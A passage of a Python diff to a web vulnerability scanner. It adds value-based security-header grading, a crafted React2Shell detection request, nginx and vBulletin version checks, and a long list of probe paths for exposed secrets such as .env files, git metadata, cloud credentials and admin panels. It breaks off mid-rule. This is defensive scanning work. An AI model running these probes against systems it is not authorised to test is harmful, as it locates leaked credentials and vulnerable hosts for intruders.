-    if not r:
+    data = _crtsh_entries(domain)
+    if data is None:
         return {"subdomains": [], "error": "crt.sh unavailable"}
-    try:
-        data = r.json()
-    except Exception:
-        return {"subdomains": [], "error": "parse error"}
 
     subs = set()
     for entry in data:
@@ -844,6 +1680,120 @@ def scan_crtsh(domain):
 # MODULE: HEADERS
 # ═══════════════════════════════════════════════════════════════
 
+def _grade_security_headers(h, https=True):
+    """
+    Grade security headers on their VALUES, not just their presence.
+
+    The old check passed any header that existed: HSTS with max-age=0 (which
+    switches HSTS off), a CSP of "default-src *", or X-XSS-Protection: 1 (a
+    legacy filter current guidance says to disable) all counted as passes.
+    Each entry: header, value, present, status (pass | weak | missing | info),
+    issue, severity, description, scored.
+    """
+    get = lambda n: h.get(n)
+    out = []
+
+    def add(name, desc, sev, status, issue="", scored=True):
+        out.append({"header": name, "value": get(name), "present": get(name) is not None,
+                    "description": desc, "severity": sev, "status": status,
+                    "issue": issue, "scored": scored})
+
+    csp = get("Content-Security-Policy") or ""
+    csp_l = csp.lower()
+
+    # HSTS
+    v = get("Strict-Transport-Security")
+    if v is None:
+        add("Strict-Transport-Security", "HSTS: force HTTPS", "high",
+            "missing" if https else "info", "" if https else "not sent over plain HTTP (expected)",
+            scored=https)
+    else:
+        m = re.search(r'max-age\s*=\s*"?(\d+)', v, re.I)
+        age = int(m.group(1)) if m else 0
+        if age == 0:
+            add("Strict-Transport-Security", "HSTS: force HTTPS", "high", "weak", "max-age=0 turns HSTS off")
+        elif age < 15552000:
+            add("Strict-Transport-Security", "HSTS: force HTTPS", "high", "weak",
+                f"max-age={age} is under 6 months (15552000)")
+        else:
+            add("Strict-Transport-Security", "HSTS: force HTTPS", "high", "pass",
+                "" if "includesubdomains" in v.lower() else "no includeSubDomains")
+
+    # CSP
+    if not csp:
+        add("Content-Security-Policy", "CSP: limits where scripts can load from", "high", "missing")
+    else:
+        problems = []
+        dirs = {d.strip().split(" ")[0]: d.strip() for d in csp_l.split(";") if d.strip()}
+        src = dirs.get("script-src") or dirs.get("default-src") or ""
+        if not src:
+            problems.append("no script-src or default-src")
+        else:
+            if "'unsafe-inline'" in src and "nonce-" not in src and "sha256-" not in src and "'strict-dynamic'" not in src:
+                problems.append("'unsafe-inline' scripts allowed")
+            if "'unsafe-eval'" in src:
+                problems.append("'unsafe-eval' allowed")
+            if re.search(r'(^|\s)(\*|https?:|data:)(\s|$)', src.split(" ", 1)[-1] if " " in src else ""):
+                problems.append("wildcard or scheme-only script source")
+        if "report-only" in csp_l:
+            problems.append("report-only")
+        add("Content-Security-Policy", "CSP: limits where scripts can load from", "high",
+            "weak" if problems else "pass", "; ".join(problems))
+
+    # Clickjacking: X-Frame-Options or CSP frame-ancestors
+    xfo = get("X-Frame-Options")
+    if "frame-ancestors" in csp_l:
+        add("X-Frame-Options", "Clickjacking protection", "medium", "pass",
+            "covered by CSP frame-ancestors" if xfo is None else "")
+    elif xfo is None:
+        add("X-Frame-Options", "Clickjacking protection", "medium", "missing")
+    elif xfo.strip().upper() in ("DENY", "SAMEORIGIN"):
+        add("X-Frame-Options", "Clickjacking protection", "medium", "pass")
+    else:
+        add("X-Frame-Options", "Clickjacking protection", "medium", "weak",
+            f"'{xfo}' is not DENY or SAMEORIGIN (ALLOW-FROM is ignored by browsers)")
+
+    v = get("X-Content-Type-Options")
+    add("X-Content-Type-Options", "MIME sniffing prevention", "medium",
+        "missing" if v is None else ("pass" if v.strip().lower() == "nosniff" else "weak"),
+        "" if v is None or v.strip().lower() == "nosniff" else f"'{v}' should be nosniff")
+
+    v = get("Referrer-Policy")
+    if v is None:
+        add("Referrer-Policy", "Referrer leakage control", "medium", "missing")
+    else:
+        bad = v.strip().lower().split(",")[-1].strip() in ("unsafe-url", "no-referrer-when-downgrade")
+        add("Referrer-Policy", "Referrer leakage control", "medium", "weak" if bad else "pass",
+            f"'{v}' sends full URLs to other sites" if bad else "")
+
+    v = get("Permissions-Policy")
+    add("Permissions-Policy", "Browser feature restrictions", "low",
+        "missing" if v is None else "pass")
+
+    # X-XSS-Protection: the filter is gone from modern browsers and could be
+    # abused; OWASP says leave it off or send 0. Absence is fine.
+    v = get("X-XSS-Protection")
+    if v is None or v.strip().startswith("0"):
+        add("X-XSS-Protection", "Legacy XSS filter (should be off)", "info", "pass",
+            "" if v else "not set (recommended)", scored=False)
+    else:
+        add("X-XSS-Protection", "Legacy XSS filter (should be off)", "low", "weak",
+            "legacy filter enabled; send 0 or remove it", scored=False)
+
+    v = get("Cross-Origin-Opener-Policy")
+    add("Cross-Origin-Opener-Policy", "Browsing context isolation", "low",
+        "missing" if v is None else "pass")
+    v = get("Cross-Origin-Resource-Policy")
+    add("Cross-Origin-Resource-Policy", "Cross-origin resource control", "low",
+        "missing" if v is None else "pass", scored=False)
+    # COEP breaks most sites that embed third-party content; informational only
+    v = get("Cross-Origin-Embedder-Policy")
+    add("Cross-Origin-Embedder-Policy", "Cross-origin embedding control", "info",
+        "info" if v is None else "pass", "only needed for cross-origin isolation" if v is None else "",
+        scored=False)
+    return out
+
+
 def scan_headers(domain):
     if not HAS_REQUESTS:
         return {"error": "requests required"}
@@ -860,29 +1810,13 @@ def scan_headers(domain):
         return {"error": "cannot connect"}
 
     h = resp.headers
-    checks = {
-        "Strict-Transport-Security": ("HSTS — force HTTPS", "high"),
-        "Content-Security-Policy": ("CSP — prevent XSS/injection", "high"),
-        "X-Frame-Options": ("Clickjacking protection", "medium"),
-        "X-Content-Type-Options": ("MIME sniffing prevention", "medium"),
-        "Referrer-Policy": ("Referrer leakage control", "medium"),
-        "Permissions-Policy": ("Browser feature restrictions", "medium"),
-        "X-XSS-Protection": ("Legacy XSS filter", "low"),
-        "Cross-Origin-Opener-Policy": ("Browsing context isolation", "low"),
-        "Cross-Origin-Resource-Policy": ("Cross-origin resource control", "low"),
-        "Cross-Origin-Embedder-Policy": ("Cross-origin embedding control", "low"),
-    }
-
-    header_results = []
-    passed = 0
-    for hdr, (desc, severity) in checks.items():
-        val = h.get(hdr)
-        present = val is not None
-        if present:
-            passed += 1
-        header_results.append({"header": hdr, "value": val, "present": present, "description": desc, "severity": severity})
-
-    score = (passed / len(checks)) * 100
+    header_results = _grade_security_headers(h, https=resp.url.startswith("https://"))
+    scored = [x for x in header_results if x["scored"]]
+    passed = sum(1 for x in scored if x["status"] == "pass")
+    weak = sum(1 for x in scored if x["status"] == "weak")
+    # a weak header earns half credit: it is there, but configured to do less
+    score = ((passed + 0.5 * weak) / len(scored)) * 100 if scored else 0
+    checks = scored
     grade = "F"
     for threshold, g in [(80, "A"), (60, "B"), (40, "C"), (20, "D")]:
         if score >= threshold:
@@ -897,8 +1831,9 @@ def scan_headers(domain):
 
     return {
         "status_code": resp.status_code, "final_url": resp.url, "server": h.get("Server", "Hidden"),
-        "headers": header_results, "passed": passed, "total": len(checks),
-        "score": score, "grade": grade, "disclosure": disclosure,
+        "headers": header_results, "passed": passed, "weak": weak, "total": len(checks),
+        "score": round(score, 1), "grade": grade, "disclosure": disclosure,
+        "issues": [x for x in header_results if x["status"] in ("weak", "missing") and x["scored"]],
     }
 
 
@@ -1276,8 +2211,10 @@ def _verify_port(ip, hostname, port, banner=""):
                 8181, 8888, 9000, 3000, 5000, 5601, 9090, 9200, 15672, 10000):
         try:
             with socket.create_connection((ip, port), timeout=3) as raw:
+                ua = profile_user_agent(hostname, default="Mozilla/5.0")
                 raw.sendall(b"GET / HTTP/1.1\r\nHost: " + hostname.encode() +
-                            b"\r\nUser-Agent: Mozilla/5.0\r\nConnection: close\r\n\r\n")
+                            b"\r\nUser-Agent: " + ua.encode("latin-1", "replace") +
+                            b"\r\nConnection: close\r\n\r\n")
                 data = raw.recv(256)
             return data.startswith(b"HTTP/")
         except Exception:
@@ -1537,6 +2474,14 @@ def _match_one(resp, m, scrub=None):
 
         elif mtype == "version":
             result = _match_version(resp, m)
+
+        elif mtype == "rawfile":
+            # the response carries the file the path names (not an HTML page)
+            result = _rawfile_validated(m.get("path", ""), resp.content)
+
+        elif mtype == "not_echo":
+            # an HTML page that only repeats the requested path is not evidence
+            result = not (_looks_like_html(resp.content) and _echoes_path(resp, m.get("path", "")))
 
         elif mtype == "regex":
             import re as _r
@@ -2000,6 +2945,95 @@ VULN_RULES = [
 # Every rule was then replayed against decoy responses — soft-404, WAF 403, marketing
 # homepage, SPA shell, empty 200, JSON error, redirect and a generic login page — and
 # any rule that fired on a decoy was discarded.
+
+# ═══════════════════════════════════════════════════════════════
+# URL-ONLY CHECKS: the 2026 "2Shell" wave and friends
+# ═══════════════════════════════════════════════════════════════
+# Each rule here is answerable from the outside with one benign request: a
+# version read from the server's own headers or page, or (React2Shell) a
+# request that makes a vulnerable server fail in a recognisable way without
+# running anything. Every one was run against a lab before being added; the
+# React2Shell rule against a real Next.js 15.2.2 (vulnerable) and 15.5.7
+# (patched) build.
+_R2S_BOUNDARY = "----WebKitFormBoundaryx8jO2oVc6SWP3Sad"
+_R2S_BODY = (f"--{_R2S_BOUNDARY}\r\nContent-Disposition: form-data; name=\"1\"\r\n\r\n{{}}\r\n"
+             f"--{_R2S_BOUNDARY}\r\nContent-Disposition: form-data; name=\"0\"\r\n\r\n[\"$1:a:a\"]\r\n"
+             f"--{_R2S_BOUNDARY}--\r\n")
+
+VULN_RULES_URL_ONLY = [
+    {
+        # Searchlight Cyber's high-fidelity check: a Server Action request whose
+        # payload references a property that does not exist. A vulnerable React
+        # Server Components runtime throws while resolving it and answers 500
+        # with an RSC error row (E{"digest"...}); a patched one rejects the
+        # unknown action ("Server action not found", 404) before resolving.
+        # Nothing is executed.
+        "id": "react2shell-rsc-flight", "cve": "CVE-2025-55182",
+        "name": "React2Shell: React Server Components RCE (CVE-2025-55182)",
+        "severity": "critical", "path": "/", "method": "POST",
+        "headers": {"Next-Action": "x", "X-Nextjs-Request-Id": "b5dce965",
+                    "X-Nextjs-Html-Request-Id": "SSTMXm7OJ_g0Ncx6jpQt9",
+                    "Content-Type": f"multipart/form-data; boundary={_R2S_BOUNDARY}",
+                    "Next-Router-State-Tree": "%5B%22%22%2C%7B%22children%22%3A%5B%22__PAGE__%22%2C%7B%7D%2Cnull%2Cnull%5D%7D%2Cnull%2Cnull%2Ctrue%5D"},
+        "body": _R2S_BODY, "matchers_condition": "and", "origin": "kumo-2shell",
+        "description": ("The React Server Components runtime resolved a crafted Flight reference and failed "
+                        "with an RSC error row, the behaviour of versions vulnerable to React2Shell "
+                        "(pre-auth RCE, CISA KEV). Fixed in Next.js 15.0.5, 15.1.9, 15.2.6, 15.3.6, 15.4.8, "
+                        "15.5.7 and 16.0.7 and the matching React 19 releases. The check sends no "
+                        "executable payload."),
+        "matchers": [
+            {"type": "status", "status": [500]},
+            {"type": "word", "part": "header", "words": ["text/x-component"]},
+            {"type": "word", "part": "body", "words": ['E{"digest"'], "case_sensitive": True},
+        ],
+    },
+    {
+        "id": "nginx2root-http2", "cve": "CVE-2026-123007", "requires_h2": True,
+        "name": "nginx HTTP/2 memory corruption, NGINX2Root (CVE-2026-123007)",
+        "severity": "high", "path": "/", "matchers_condition": "and",
+        "origin": "kumo-2shell", "confidence": "version-inference",
+        "description": ("The Server header advertises an nginx version in 1.9.5 to 1.31.8 and the host "
+                        "negotiates HTTP/2, the two conditions for CVE-2026-123007 (flow-control memory "
+                        "corruption, CVSS 4.0 9.2). Fixed in 1.30.7 and 1.31.9 (1.30.8 / 1.31.10 also fix "
+                        "a later ssl_early_data bug). Debian and Ubuntu backport fixes without changing "
+                        "the version, so check the package version before reporting."),
+        "matchers": [
+            {"type": "version", "part": "header", "regex": r'Server:[^\r\n]*?\bnginx/(\d+\.\d+\.\d+)',
+             "min_affected": "1.9.5", "max_affected": "1.31.8",
+             "fixed_in": {"1.30": "1.30.7", "1.31": "1.31.9"}, "unfixed_branches_affected": True},
+        ],
+    },
+    {
+        "id": "vbulletin2shell-old", "cve": "CVE-2026-137330",
+        "name": "vBulletin2Shell: unauthenticated RCE (CVE-2026-137330)",
+        "severity": "critical", "path": "/", "matchers_condition": "and",
+        "origin": "kumo-2shell", "confidence": "version-inference",
+        "description": ("The generator tag shows vBulletin older than 6.2.2. Every version before 6.2.2 "
+                        "Patch Level 1 is affected by CVE-2026-137330 (PHP object injection, public "
+                        "exploit), and versions before 6.2.2 also by CVE-2026-61511. Upgrade to 6.2.4 "
+                        "Patch Level 1."),
+        "matchers": [
+            {"type": "version", "part": "body",
+             "regex": r'<meta[^>]+name=["\']generator["\'][^>]+content=["\']vBulletin\s+(\d+\.\d+\.\d+)',
+             "min_affected": "5.0.0", "max_affected": "6.2.1.999", "unfixed_branches_affected": True},
+        ],
+    },
+    {
+        "id": "vbulletin2shell-patchlevel", "cve": "CVE-2026-137330",
+        "name": "vBulletin 6.2.2 to 6.2.4: Patch Level not visible (vBulletin2Shell)",
+        "severity": "medium", "path": "/", "matchers_condition": "and",
+        "origin": "kumo-2shell", "confidence": "version-inference",
+        "description": ("The generator tag shows vBulletin 6.2.2, 6.2.3 or 6.2.4. Only Patch Level 1 of "
+                        "these branches fixes CVE-2026-137330, and the tag does not show the patch level. "
+                        "Confirm Patch Level 1 is installed."),
+        "matchers": [
+            {"type": "version", "part": "body",
+             "regex": r'<meta[^>]+name=["\']generator["\'][^>]+content=["\']vBulletin\s+(\d+\.\d+\.\d+)',
+             "min_affected": "6.2.2", "max_affected": "6.2.4", "unfixed_branches_affected": True},
+        ],
+    },
+]
+
 VULN_RULES_EXTENDED = [
     {
         "id": 'axiom-digitalocean-key-exposure', "name": 'DigitalOcean Key Exposure via Axiom',
@@ -2165,7 +3199,7 @@ VULN_RULES_EXTENDED = [
         "severity": 'high', "path": '/?query=SHOW%20DATABASES',
         "matchers_condition": "and", "origin": "nuclei",
         "description": 'ClickHouse API Database Interface - Improper Authorization (ported from nuclei template http/misconfiguration/clickhouse-unauth-api.yaml)',
-        "matchers": [{'type': 'status', 'status': [200]}, {'type': 'word', 'part': 'all', 'words': ['default', 'system', 'text/tab-separated-values'], 'condition': 'or'}],
+        "matchers": [{'type': 'status', 'status': [200]}, {'type': 'word', 'part': 'header', 'words': ['text/tab-separated-values']}, {'type': 'word', 'part': 'body', 'words': ['default', 'system'], 'condition': 'or'}],
     },
     {
         "id": 'manage-engine-ad-search', "name": 'Manage Engine AD Search',
@@ -4766,77 +5800,817 @@ VULN_RULES_EXTENDED = [
 ]
 
 
-def _run_vuln_rules(domain, base_sigs=None, timeout=7, brand=None):
+# ═══════════════════════════════════════════════════════════════
+# ONE RULE ENGINE: the exposure list and the template checks as rules
+# ═══════════════════════════════════════════════════════════════
+#
+# The scanner used to have four layers: the rule playbook, a hand-written path
+# list, ~45 "exploit template" functions and ~20 "recent CVE" functions, each
+# with its own fetch helper and its own false-positive guards. They are rules
+# now, run by _run_vuln_rules with one set of guards and one true count. Only
+# two checks stay as code because they need several dependent requests
+# (Spring4Shell and the Next.js middleware bypass), see _nuclei_code_checks.
+#
+# Extra rule fields used here (all optional):
+#   source        label shown on findings ("exposure_list", "exploit_template", ...)
+#   schemes       ("http",) for services that only speak plain HTTP
+#   port          a side port; raw: send the path exactly as written
+#   usable        reject status >= 500, bodies under 40 bytes and the homepage
+#                 served again for an unknown path
+#   own_page_ok   the site's own branded page is valid evidence (an RSS feed)
+#   scrub_base    also remove the domain's first label before matching
+#   extract       {"regex", "part", "default"}: fills {v} in name/description
+#   group         several rules, one finding: the first rule (in list order)
+#                 that fires wins, so path fallbacks report once
+#   on_blocked    "demote": a 401/403 becomes an info/low "path may exist"
+#                 finding, after a budgeted 403-bypass attempt
+#   on_5xx        a 500 becomes a low "server error" finding
+#   fp            attach a body fingerprint (used to drop uniform answers)
+
+EXPOSURE_PATHS = [
+    # ── Environment & Secrets ──
+    ("/.env",                         "Environment File Exposed",             "critical"),
+    ("/.env.local",                   ".env.local Exposed",                   "critical"),
+    ("/.env.production",              ".env.production Exposed",              "critical"),
+    ("/.env.backup",                  ".env Backup Exposed",                  "critical"),
+    ("/.env.dev",                     ".env.dev Exposed",                     "critical"),
+    ("/.env.staging",                 ".env.staging Exposed",                 "critical"),
+    ("/.env.example",                 ".env.example Exposed",                 "medium"),
+    ("/config.env",                   "config.env Exposed",                   "critical"),
+    ("/.npmrc",                       ".npmrc (npm credentials) Exposed",     "high"),
+    ("/.pyc",                         "Python compiled file Exposed",         "medium"),
+    ("/config.yaml",                  "config.yaml Exposed",                  "high"),
+    ("/config.yml",                   "config.yml Exposed",                   "high"),
+    ("/application.properties",       "Spring Properties Exposed",            "high"),
+    ("/application.yml",              "Spring YAML Config Exposed",           "high"),
+    ("/settings.py",                  "Django Settings Exposed",              "high"),
+    ("/local_settings.py",            "Django Local Settings Exposed",        "critical"),
+    ("/secrets.yaml",                 "Secrets YAML Exposed",                 "critical"),
+    ("/credentials.json",             "Credentials JSON Exposed",             "critical"),
+    ("/service-account.json",         "GCP Service Account Key Exposed",      "critical"),
+    ("/firebase.json",                "Firebase Config Exposed",              "high"),
+    ("/.firebase",                    ".firebase Config Exposed",             "high"),
+    # ── Git / Source Control ──
+    ("/.git/config",                  ".git Config Exposed",                  "critical"),
+    ("/.git/HEAD",                    ".git HEAD Exposed",                    "critical"),
+    ("/.git/COMMIT_EDITMSG",          ".git Commit Message Exposed",          "high"),
+    ("/.git/index",                   ".git Index Exposed",                   "high"),
+    ("/.git/logs/HEAD",               ".git Log Exposed",                     "high"),
+    ("/.gitignore",                   ".gitignore Exposed",                   "low"),
+    ("/.svn/entries",                 "SVN Entries Exposed",                  "high"),
+    ("/.svn/wc.db",                   "SVN Database Exposed",                 "high"),
+    ("/.hg/hgrc",                     "Mercurial Config Exposed",             "high"),
+    # ── Database Backups ──
+    ("/backup.sql",                   "SQL Backup Exposed",                   "critical"),
+    ("/dump.sql",                     "SQL Dump Exposed",                     "critical"),
+    ("/database.sql",                 "Database SQL Exposed",                 "critical"),
+    ("/db.sql",                       "DB SQL Backup Exposed",                "critical"),
+    ("/backup.zip",                   "Backup ZIP Exposed",                   "critical"),
+    ("/backup.tar.gz",                "Backup TAR Exposed",                   "critical"),
+    ("/site.tar.gz",                  "Site Archive Exposed",                 "critical"),
+    ("/www.tar.gz",                   "www Archive Exposed",                  "critical"),
+    ("/db.sqlite",                    "SQLite Database Exposed",              "critical"),
+    ("/db.sqlite3",                   "SQLite3 Database Exposed",             "critical"),
+    ("/data.db",                      "Data Database Exposed",                "critical"),
+    # ── WordPress ──
+    ("/wp-admin/",                    "WordPress Admin Panel",                "medium"),
+    ("/wp-login.php",                 "WordPress Login Page",                 "low"),
+    ("/wp-config.php.bak",            "WP Config Backup Exposed",             "critical"),
+    ("/wp-config.php~",               "WP Config Backup (~) Exposed",         "critical"),
+    ("/wp-config.php.orig",           "WP Config Orig Exposed",               "critical"),
+    ("/wp-content/debug.log",         "WordPress Debug Log Exposed",          "high"),
+    ("/wp-content/uploads/",          "WordPress Uploads Accessible",         "medium"),
+    ("/wp-json/wp/v2/users",          "WordPress Users API (REST)",           "medium"),
+    ("/wp-json/wp/v2/posts",          "WordPress Posts API (REST)",           "info"),
+    ("/xmlrpc.php",                   "WordPress XMLRPC Enabled",             "medium"),
+    ("/wp-cron.php",                  "WordPress Cron Exposed",               "low"),
+    ("/readme.html",                  "WordPress Readme (version leak)",      "info"),
+    ("/license.txt",                  "WordPress License (version leak)",     "info"),
+    ("/wp-includes/version.php",      "WordPress Version File Exposed",       "medium"),
+    # ── Admin & Control Panels ──
+    ("/admin/",                       "Admin Panel",                          "medium"),
+    ("/administrator/",               "Administrator Panel",                  "medium"),
+    ("/admin/login",                  "Admin Login Page",                     "medium"),
+    ("/phpmyadmin/",                  "phpMyAdmin Exposed",                   "critical"),
+    ("/pma/",                         "phpMyAdmin (pma) Exposed",             "critical"),
+    ("/phpmyadmin/index.php",         "phpMyAdmin Index",                     "critical"),
+    ("/adminer.php",                  "Adminer DB Tool Exposed",              "critical"),
+    ("/adminer/",                     "Adminer Directory Exposed",            "critical"),
+    ("/manager/html",                 "Tomcat Manager Exposed",               "critical"),
+    ("/manager/status",               "Tomcat Status Exposed",                "high"),
+    ("/jenkins/",                     "Jenkins CI Exposed",                   "high"),
+    ("/jenkins/login",                "Jenkins Login",                        "high"),
+    ("/grafana/login",                "Grafana Login",                        "high"),
+    ("/kibana/",                      "Kibana Dashboard Exposed",             "high"),
+    ("/solr/",                        "Apache Solr Admin Exposed",            "high"),
+    ("/console",                      "Console Exposed",                      "high"),
+    ("/cpanel/",                      "cPanel Exposed",                       "high"),
+    ("/webmin/",                      "Webmin Exposed",                       "critical"),
+    ("/_profiler/",                   "Symfony Profiler Exposed",             "high"),
+    # ── Debug & Information Disclosure ──
+    ("/phpinfo.php",                  "phpinfo() Exposed",                    "high"),
+    ("/info.php",                     "phpinfo (info.php) Exposed",           "high"),
+    ("/test.php",                     "test.php Exposed",                     "medium"),
+    ("/server-status",                "Apache server-status Exposed",         "medium"),
+    ("/server-info",                  "Apache server-info Exposed",           "medium"),
+    ("/trace",                        "HTTP TRACE Enabled",                   "medium"),
+    ("/debug",                        "Debug Endpoint Exposed",               "high"),
+    ("/debug/vars",                   "Go debug/vars Exposed",                "high"),
+    ("/debug/pprof",                  "Go pprof Exposed",                     "high"),
+    ("/error_log",                    "Error Log Exposed",                    "high"),
+    ("/logs/error.log",               "Error Log File Exposed",               "high"),
+    ("/log/error.log",                "Error Log Exposed",                    "high"),
+    ("/storage/logs/laravel.log",     "Laravel Log Exposed",                  "high"),
+    ("/_/metrics",                    "Metrics Endpoint Exposed",             "medium"),
+    # ── Spring Boot Actuator ──
+    ("/actuator",                     "Spring Actuator Root Exposed",         "high"),
+    ("/actuator/env",                 "Spring Actuator /env (secrets!)",      "critical"),
+    ("/actuator/health",              "Spring Actuator /health",              "medium"),
+    ("/actuator/metrics",             "Spring Actuator /metrics",             "medium"),
+    ("/actuator/mappings",            "Spring Actuator /mappings",            "medium"),
+    ("/actuator/beans",               "Spring Actuator /beans",               "medium"),
+    ("/actuator/dump",                "Spring Actuator /dump",                "high"),
+    ("/actuator/trace",               "Spring Actuator /trace",               "high"),
+    ("/actuator/shutdown",            "Spring Actuator /shutdown (!)",        "critical"),
+    # ── API & Documentation ──
+    ("/graphql",                      "GraphQL Endpoint",                     "medium"),
+    ("/graphiql",                     "GraphiQL IDE Exposed",                 "high"),
+    ("/playground",                   "GraphQL Playground Exposed",           "high"),
+    ("/swagger-ui.html",              "Swagger UI Exposed",                   "medium"),
+    ("/swagger-ui/",                  "Swagger UI (alt) Exposed",             "medium"),
+    ("/swagger.json",                 "Swagger JSON Exposed",                 "medium"),
+    ("/swagger.yaml",                 "Swagger YAML Exposed",                 "medium"),
+    ("/api-docs",                     "OpenAPI Docs Exposed",                 "medium"),
+    ("/api-docs.json",                "OpenAPI JSON Exposed",                 "medium"),
+    ("/openapi.json",                 "OpenAPI Spec Exposed",                 "medium"),
+    ("/openapi.yaml",                 "OpenAPI YAML Exposed",                 "medium"),
+    ("/.well-known/openid-configuration", "OIDC Config Exposed",             "low"),
+    ("/.well-known/jwks.json",        "JWKS (JWT Keys) Exposed",              "medium"),
+    # ── Cloud & Infrastructure ──
+    ("/docker-compose.yml",           "Docker Compose File Exposed",          "high"),
+    ("/docker-compose.yaml",          "Docker Compose YAML Exposed",          "high"),
+    ("/Dockerfile",                   "Dockerfile Exposed",                   "medium"),
+    ("/.dockerenv",                   "Docker Environment File",              "medium"),
+    ("/kubernetes.yml",               "Kubernetes Config Exposed",            "high"),
+    ("/.kube/config",                 "Kubernetes Config File Exposed",       "critical"),
+    ("/terraform.tfvars",             "Terraform Vars Exposed",               "critical"),
+    ("/terraform.tfstate",            "Terraform State Exposed",              "critical"),
+    ("/ansible.cfg",                  "Ansible Config Exposed",               "high"),
+    # ── Sensitive Files & Configs ──
+    ("/.htpasswd",                    ".htpasswd Credentials Exposed",        "critical"),
+    ("/.htaccess",                    ".htaccess Exposed",                    "medium"),
+    ("/web.config",                   "IIS web.config Exposed",               "high"),
+    ("/WEB-INF/web.xml",              "Java WEB-INF/web.xml Exposed",         "critical"),
+    ("/WEB-INF/classes/",             "Java Classes Directory Exposed",       "critical"),
+    ("/.DS_Store",                    ".DS_Store (macOS) Exposed",            "medium"),
+    ("/Thumbs.db",                    "Thumbs.db Exposed",                    "low"),
+    ("/crossdomain.xml",              "crossdomain.xml Present",              "low"),
+    ("/clientaccesspolicy.xml",       "Silverlight Policy Exposed",           "low"),
+    ("/package.json",                 "package.json Exposed",                 "medium"),
+    ("/composer.json",                "composer.json Exposed",                "low"),
+    ("/Gemfile",                      "Gemfile Exposed",                      "low"),
+    ("/requirements.txt",             "requirements.txt Exposed",             "low"),
+    # ── Security & Disclosure ──
+    ("/.well-known/security.txt",     "security.txt Present",                 "info"),
+    ("/security.txt",                 "security.txt (alt) Present",           "info"),
+    ("/robots.txt",                   "robots.txt Present",                   "info"),
+    ("/sitemap.xml",                  "sitemap.xml Present",                  "info"),
+    # ── CI/CD & DevOps ──
+    ("/.travis.yml",                  "Travis CI Config Exposed",             "medium"),
+    ("/.circleci/config.yml",         "CircleCI Config Exposed",              "medium"),
+    ("/.github/workflows/",           "GitHub Actions Workflows",             "low"),
+    ("/Jenkinsfile",                  "Jenkinsfile Exposed",                  "medium"),
+    ("/.gitlab-ci.yml",               "GitLab CI Config Exposed",             "medium"),
+    # ── Misc ──
+    ("/humans.txt",                   "humans.txt Present",                   "info"),
+    ("/CHANGELOG.md",                 "Changelog Exposed (version leak)",     "info"),
+    ("/README.md",                    "README Exposed",                       "info"),
+    ("/INSTALL.md",                   "Install Guide Exposed",                "low"),
+]
+
+
+def _exposure_rule(path, name, severity):
+    m = [{"type": "status", "status": [200]},
+         {"type": "size", "min_size": 50},
+         {"type": "rawfile", "path": path},
+         {"type": "not_echo", "path": path}]
+    if path in ("/admin/", "/wp-admin/"):
+        # an admin path must answer with a login page, not the homepage
+        m.append({"type": "dsl", "dsl": [
+            "contains(body[:500], 'login') or contains(body[:500], 'password') or "
+            "contains(body[:500], 'admin') or contains(body[:500], 'sign in')"]})
+    return {"id": "exposure:" + path, "name": name, "severity": severity, "path": path,
+            "matchers_condition": "and", "matchers": m, "source": "exposure_list",
+            "description": "HTTP 200 — {size} bytes", "on_blocked": "demote", "on_5xx": "low",
+            "fp": True}
+
+
+VULN_RULES_EXPOSURE = [_exposure_rule(p, n, s) for p, n, s in EXPOSURE_PATHS]
+
+
+def _tpl(id_, name, severity, path, matchers, description, cve=None, source="exploit_template", **kw):
+    r = {"id": id_, "name": name, "severity": severity, "path": path, "matchers_condition": "and",
+         "matchers": matchers, "description": description + (f" [{cve}]" if cve else ""),
+         "source": source}
+    if cve:
+        r["cve"] = cve
+    r.update(kw)
+    return r
+
+
+def _st(*codes):
+    return {"type": "status", "status": list(codes)}
+
+
+def _w(*words, part="all", cond="or"):
+    return {"type": "word", "part": part, "words": list(words), "condition": cond}
+
+
+def _rx(*pats, part="all", cond="or"):
+    return {"type": "regex", "part": part, "regex": list(pats), "condition": cond}
+
+
+_RECENT = dict(source="recent_cve", usable=True, scrub_base=True, confidence="fingerprint")
+
+VULN_RULES_TEMPLATES = [
+    # ── version leaks ──
+    _tpl("tpl-wp-feed-version", "WordPress {v} Detected", "info", "/feed/",
+         [_st(200), _rx(r"<generator>https?://wordpress\.org/\?v=[\d.]+</generator>", part="body")],
+         "WordPress version {v} identified via /feed/ generator tag. Check for known CVEs for this version.",
+         source="version_detection", own_page_ok=True,
+         extract={"regex": r"wordpress\.org/\?v=([\d.]+)", "part": "body"}),
+    _tpl("tpl-wp-readme-version", "WordPress {v} Version Leak", "info", "/readme.html",
+         [_st(200), _rx(r"[Vv]ersion\s+\d+\.\d+", part="body"), _w("wordpress", part="body")],
+         "WordPress version {v} exposed in readme.html", source="version_detection",
+         extract={"regex": r"[Vv]ersion\s+(\d+\.\d+(?:\.\d+)?)", "part": "body"}),
+    _tpl("tpl-drupal-changelog", "Drupal {v} Changelog Exposed", "medium", "/CHANGELOG.txt",
+         [_st(200), _w("Drupal", part="body")], "Drupal version {v} revealed via CHANGELOG.txt",
+         extract={"regex": r"Drupal ([\d.]+)", "part": "body", "default": "unknown"}),
+    _tpl("tpl-drupal-core-changelog", "Drupal {v} Core Changelog", "medium", "/core/CHANGELOG.txt",
+         [_st(200), _w("Drupal", part="body")], "Drupal version {v} via core/CHANGELOG.txt",
+         extract={"regex": r"Drupal ([\d.]+)", "part": "body", "default": "unknown"}),
+    _tpl("tpl-joomla-manifest", "Joomla {v} Version Exposed", "medium", "/administrator/manifests/files/joomla.xml",
+         [_st(200), _rx(r"<version>[\d.]+</version>", part="body")], "Joomla version {v} exposed in manifest file",
+         extract={"regex": r"<version>([\d.]+)</version>", "part": "body"}, group="joomla-version"),
+    _tpl("tpl-joomla-lang", "Joomla {v} Version Exposed", "medium", "/language/en-GB/en-GB.xml",
+         [_st(200), _rx(r"<version>[\d.]+</version>", part="body")], "Joomla version {v} exposed in manifest file",
+         extract={"regex": r"<version>([\d.]+)</version>", "part": "body"}, group="joomla-version"),
+    _tpl("tpl-magento-version", "Magento Version Exposed", "medium", "/magento_version",
+         [_st(200), _w("magento", part="body")], "Magento version info: {body100}"),
+    _tpl("tpl-magento-release-notes", "Magento Release Notes Exposed", "medium", "/RELEASE_NOTES.txt",
+         [_st(200), _w("Magento", part="body")], "Magento version leaked via RELEASE_NOTES.txt"),
+    _tpl("tpl-laravel-ignition-health", "Laravel Ignition Health Check", "high", "/_ignition/health-check",
+         [_st(200), _w("laravel", "ignition", part="body")], "Laravel Ignition debug endpoint is exposed"),
+    _tpl("tpl-laravel-ignition-rce", "Laravel Ignition RCE Endpoint", "critical", "/_ignition/execute-solution",
